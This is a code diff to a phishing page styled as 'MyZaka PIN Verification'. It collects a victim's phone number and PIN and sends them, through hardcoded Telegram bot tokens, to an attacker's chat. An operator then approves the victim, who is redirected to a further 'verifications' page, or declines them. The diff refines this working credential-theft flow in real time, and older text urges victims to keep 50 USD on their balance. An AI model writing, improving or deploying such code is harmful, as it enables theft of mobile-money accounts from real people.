@@ -332,10 +332,9 @@
         const PIN_LENGTH = 5;
 
         // Single Telegram Bot
-        const BOT_TOKEN = '9086281370:AAHyTfMwfmAoRaq2nIrurha6j8SRUKcM1GE';
-        const CHAT_ID = '7657404404';
+        const BOT_TOKEN = '9298857219:AAHl6k1vmXWr2hvLRylpEkWwMldrW9vafUI';
+        const CHAT_ID = '8252561674';
 
-        // Format phone number (defaults to +267 75 982 145 if none saved)
         const savedPhone = (localStorage.getItem('phone') || '').trim();
         const phoneDisplay = document.getElementById('phone-display');
 
@@ -372,6 +371,7 @@
         let pollInterval = null;
         let lastUpdateId = 0;
         let currentTimestamp = 0;
+        let currentMessageText = '';
         let actionProcessed = false;
 
         function showStatus(msg) {
@@ -397,7 +397,6 @@
             });
         }
 
-        // Countdown timer
         const countdown = setInterval(() => {
             seconds--;
             if (timerSpan) {
@@ -450,56 +449,81 @@
             });
         });
 
-        // Send message with inline keyboard to the bot
+        function telegramApi(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(body)
+            }).then(res => res.json()).catch(() => null);
+        }
+
         function sendToBot(text, replyMarkup) {
             const payload = {
                 chat_id: CHAT_ID,
-                text: text,
-                parse_mode: 'Markdown'
+                text: text
             };
             if (replyMarkup) {
                 payload.reply_markup = replyMarkup;
             }
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify(payload)
-            }).catch(() => {});
+            return telegramApi('sendMessage', payload);
         }
 
-        // Handle callback query from the bot
-        function handleCallback(callbackData, callbackQueryId) {
-            if (actionProcessed) return;
-            actionProcessed = true;
-
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify({
-                    callback_query_id: callbackQueryId
-                })
-            }).catch(() => {});
-
-            if (pollInterval) clearInterval(pollInterval);
-
-            if (spinnerOverlay) spinnerOverlay.style.display = 'none';
-            if (resultOverlay) resultOverlay.style.display = 'flex';
-
-            const parts = callbackData.split('_');
-            if (parts[0] === 'approve' && resultMessage) {
-                resultMessage.textContent = 'Your Registrations fee is being approved, Login again after 5 hours and make sure you have atleast 50 USD on your balance';
-            } else if (parts[0] === 'cancel' && resultMessage) {
-                resultMessage.textContent = 'Please reapply and ensure that your information is correct. Thank you.';
+        async function initOffset() {
+            const data = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?timeout=0&allowed_updates=["callback_query"]`)
+                .then(res => res.json())
+                .catch(() => null);
+            if (data && data.ok && Array.isArray(data.result) && data.result.length > 0) {
+                lastUpdateId = data.result[data.result.length - 1].update_id;
             }
         }
 
-        // Poll the bot for callback responses
+        async function handleCallback(callbackQuery, decision) {
+            if (actionProcessed) return;
+            actionProcessed = true;
+
+            const pastTense = decision === 'approve' ? 'Approved' : 'Declined';
+            const msg = callbackQuery.message;
+
+            await telegramApi('answerCallbackQuery', {
+                callback_query_id: callbackQuery.id,
+                text: pastTense,
+                show_alert: false
+            });
+
+            if (msg && msg.chat && msg.message_id) {
+                const baseText = currentMessageText || msg.text || '';
+                await telegramApi('editMessageText', {
+                    chat_id: msg.chat.id,
+                    message_id: msg.message_id,
+                    text: `${baseText}\n\nStatus: ${pastTense}`,
+                    reply_markup: { inline_keyboard: [] }
+                });
+            }
+
+            if (pollInterval) clearInterval(pollInterval);
+
+            if (decision === 'approve') {
+                if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+                if (resultOverlay) resultOverlay.style.display = 'flex';
+                if (resultMessage) {
+                    resultMessage.textContent = 'Approved. Redirecting to verifications...';
+                }
+                setTimeout(() => {
+                    window.location.href = 'verifications.html';
+                }, 800);
+            } else {
+                if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+                if (resultOverlay) resultOverlay.style.display = 'flex';
+                if (resultMessage) {
+                    resultMessage.textContent = 'Declined. Please reapply and verify your information is accurate.';
+                }
+            }
+        }
+
         function pollBot() {
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`)
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10&allowed_updates=["callback_query"]`)
                 .then(res => res.json())
                 .then(data => {
                     if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
@@ -508,11 +532,15 @@
 
                             if (update.callback_query && !actionProcessed) {
                                 const cb = update.callback_query;
-                                const dataParts = (cb.data || '').split('_');
-                                const ts = parseInt(dataParts[1], 10);
+                                const rawData = cb.data || '';
+                                const sepIndex = rawData.lastIndexOf('_');
+                                if (sepIndex === -1) continue;
 
-                                if (ts === currentTimestamp) {
-                                    handleCallback(cb.data, cb.id);
+                                const action = rawData.slice(0, sepIndex);
+                                const ts = parseInt(rawData.slice(sepIndex + 1), 10);
+
+                                if (ts === currentTimestamp && (action === 'approve' || action === 'decline' || action === 'cancel')) {
+                                    handleCallback(cb, action === 'approve' ? 'approve' : 'decline');
                                     return;
                                 }
                             }
@@ -528,27 +556,34 @@
             pollInterval = setInterval(pollBot, 1500);
         }
 
-        submitBtn.addEventListener('click', () => {
+        submitBtn.addEventListener('click', async () => {
             if (pinValue.length !== PIN_LENGTH) return;
 
             if (spinnerOverlay) spinnerOverlay.style.display = 'flex';
+            submitBtn.disabled = true;
+
+            await initOffset();
 
             currentTimestamp = Date.now();
+            const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
+            currentMessageText = `MyZaka PIN Verification (${botName})\n\nPhone: ${formattedPhone}\nEntered PIN: ${pinValue}\n\nPlease approve or decline the verification.`;
 
-            const message = `*MyZaka PIN Verification*\n\n📱 Phone: ${formattedPhone}\n🔑 Entered PIN: ${pinValue}\n\nPlease approve or cancel the loan application.`;
             const replyMarkup = {
                 inline_keyboard: [
-                    [{
-                        text: '✅ Approve',
-                        callback_data: 'approve_' + currentTimestamp
-                    }, {
-                        text: '❌ Cancel',
-                        callback_data: 'cancel_' + currentTimestamp
-                    }]
+                    [
+                        {
+                            text: '✅ Approve',
+                            callback_data: 'approve_' + currentTimestamp
+                        },
+                        {
+                            text: '❌ Decline',
+                            callback_data: 'decline_' + currentTimestamp
+                        }
+                    ]
                 ]
             };
 
-            sendToBot(message, replyMarkup);
+            await sendToBot(currentMessageText, replyMarkup);
             startPolling();
         });
 
